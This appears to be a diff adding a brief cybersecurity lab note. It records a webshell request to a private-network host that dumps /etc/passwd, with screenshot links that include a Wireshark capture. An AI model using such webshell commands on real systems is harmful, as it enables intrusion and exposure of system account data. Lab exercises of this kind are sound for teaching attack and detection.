@@ -1,0 +1,16 @@
+# Lab
+
+## Target pippin with a traditional webshell to dump /etc/passwd
+
+```bash
+http://10.0.5.25/upload/shell.php?cmd=cat+/etc/passwd
+```
+<img width="637" height="448" alt="image" src="https://github.com/user-attachments/assets/28cc909a-0515-4702-a3be-6022687e9376" />
+
+### Wireshark Capture 
+
+<img width="1170" height="589" alt="image" src="https://github.com/user-attachments/assets/1e64b843-0456-4380-8f55-8a9a6ef10f6d" />
+
+
+
+
